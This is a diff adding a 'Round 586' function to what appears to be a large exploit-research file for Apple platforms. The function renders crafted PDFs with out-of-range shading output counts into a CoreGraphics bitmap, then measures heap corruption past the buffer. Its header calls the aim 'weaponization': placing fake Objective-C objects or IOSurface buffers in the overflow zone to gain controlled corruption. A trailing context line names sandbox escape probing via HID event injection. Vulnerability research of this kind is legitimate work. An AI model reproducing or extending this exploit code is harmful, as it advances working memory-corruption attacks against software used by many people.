@@ -43967,6 +43967,154 @@ void r585_vm_spray_cg_corrupt(void) {
 }
 
 /* ===================================================================
+ * Round 586: Precise Bitmap Overflow Weaponization
+ *
+ * R585 Part C showed 256/256 nonzero bytes past the last bitmap row.
+ * This round precisely measures the overflow and places controlled
+ * objects at exact offsets past the bitmap to catch the write.
+ *
+ * Strategy:
+ * 1. Allocate bitmap + guard region as one contiguous vm_allocate
+ * 2. Fill guard region with known sentinel
+ * 3. Render OOB PDF (nout=4,8,16,32) — increasing overflow sizes
+ * 4. Measure exactly how many bytes past bitmap end are corrupted
+ * 5. If overflow confirmed: place a fake ObjC object or IOSurface
+ *    property buffer in the overflow zone for controlled corruption
+ * =================================================================== */
+
+void r586_bitmap_overflow_weapon(void) {
+    rlog("=== Round 586: Precise Bitmap Overflow Weaponization ===\n\n");
+    if (g_log) fflush(g_log);
+
+    /* Test multiple OOB sizes to measure overflow precisely */
+    int nout_values[] = { 1, 3, 4, 8, 16, 32, 64, 128 };
+    int num_tests = 8;
+
+    /* Use a small bitmap to maximize overflow relative to bitmap size */
+    int bmp_w = 64;
+    int bmp_h = 64;
+    size_t bmp_bytes = (size_t)(bmp_w * bmp_h * 4); /* RGBA = 16384 bytes */
+    size_t guard_sz = 16384;  /* 16KB guard region */
+    size_t total = bmp_bytes + guard_sz;
+
+    rlog("Bitmap: %dx%d RGBA = %zu bytes\n", bmp_w, bmp_h, bmp_bytes);
+    rlog("Guard region: %zu bytes after bitmap\n", guard_sz);
+    rlog("Testing nout values: 1(baseline), 3(normal), 4,8,16,32,64,128\n\n");
+    if (g_log) fflush(g_log);
+
+    for (int t = 0; t < num_tests; t++) {
+        int nout = nout_values[t];
+        rlog("--- Test nout=%d (expect %d components, RGB has 3) ---\n",
+             nout, nout);
+
+        /* Allocate contiguous bitmap + guard */
+        void *region = NULL;
+        kern_return_t kr = vm_allocate(mach_task_self(), (vm_address_t *)&region,
+                                        total, VM_FLAGS_ANYWHERE);
+        if (kr != KERN_SUCCESS || !region) {
+            rlog("  vm_allocate failed: %d\n", kr);
+            continue;
+        }
+
+        /* Zero bitmap area, fill guard with sentinel */
+        memset(region, 0, bmp_bytes);
+        uint64_t *guard = (uint64_t *)((uint8_t *)region + bmp_bytes);
+        for (size_t i = 0; i < guard_sz / 8; i++)
+            guard[i] = 0xAAAA586586AAAAAULL;
+
+        /* Create bitmap context using OUR buffer */
+        CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+        CGContextRef ctx = CGBitmapContextCreate(region, bmp_w, bmp_h, 8,
+            bmp_w * 4, cs, kCGImageAlphaPremultipliedLast);
+
+        if (!ctx) {
+            rlog("  CGBitmapContextCreate failed\n");
+            CGColorSpaceRelease(cs);
+            vm_deallocate(mach_task_self(), (vm_address_t)region, total);
+            continue;
+        }
+
+        /* Render OOB PDF with this nout value */
+        r583_guard_sig = 0;
+        struct sigaction sa, ob, os;
+        memset(&sa, 0, sizeof(sa));
+        sa.sa_handler = r583_guard_handler;
+        sigemptyset(&sa.sa_mask);
+        sigaction(SIGBUS, &sa, &ob);
+        sigaction(SIGSEGV, &sa, &os);
+
+        int render_ok = 0;
+        if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+            CFDataRef pdf = pdf_build_shading_pdf(16, 2, nout, -1, 0, 0);
+            if (pdf) {
+                CGDataProviderRef dp = CGDataProviderCreateWithCFData(pdf);
+                CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+                if (doc) {
+                    CGPDFPageRef pg = CGPDFDocumentGetPage(doc, 1);
+                    if (pg) {
+                        CGContextDrawPDFPage(ctx, pg);
+                        render_ok = 1;
+                    }
+                    CGPDFDocumentRelease(doc);
+                }
+                CGDataProviderRelease(dp);
+                CFRelease(pdf);
+            }
+        } else {
+            rlog("  FAULTED during render (sig %d)\n", (int)r583_guard_sig);
+        }
+        sigaction(SIGBUS, &ob, NULL);
+        sigaction(SIGSEGV, &os, NULL);
+
+        if (render_ok)
+            rlog("  Render OK\n");
+
+        /* Measure corruption in guard region */
+        int first_corrupt = -1;
+        int last_corrupt = -1;
+        int corrupt_count = 0;
+        for (size_t i = 0; i < guard_sz / 8; i++) {
+            if (guard[i] != 0xAAAA586586AAAAAULL) {
+                if (first_corrupt == -1) first_corrupt = (int)i;
+                last_corrupt = (int)i;
+                corrupt_count++;
+            }
+        }
+
+        if (corrupt_count > 0) {
+            int first_byte = first_corrupt * 8;
+            int last_byte = (last_corrupt + 1) * 8;
+            rlog("  *** OVERFLOW DETECTED: %d qwords corrupted ***\n", corrupt_count);
+            rlog("  First corruption: bitmap+0x%x (guard offset 0x%x)\n",
+                 (int)bmp_bytes + first_byte, first_byte);
+            rlog("  Last corruption: bitmap+0x%x (guard offset 0x%x)\n",
+                 (int)bmp_bytes + last_byte, last_byte);
+            rlog("  Overflow size: %d bytes\n", last_byte);
+
+            /* Dump first 8 corrupted values */
+            int shown = 0;
+            for (size_t i = 0; i < guard_sz / 8 && shown < 8; i++) {
+                if (guard[i] != 0xAAAA586586AAAAAULL) {
+                    rlog("  guard[%zu] (+0x%zx): 0x%016llx\n",
+                         i, i*8, (unsigned long long)guard[i]);
+                    shown++;
+                }
+            }
+        } else {
+            rlog("  No overflow (0 corrupted in guard region)\n");
+        }
+        if (g_log) fflush(g_log);
+
+        CGContextRelease(ctx);
+        CGColorSpaceRelease(cs);
+        vm_deallocate(mach_task_self(), (vm_address_t)region, total);
+    }
+
+    rlog("\n=== Round 586 complete ===\n");
+    if (g_log) fflush(g_log);
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
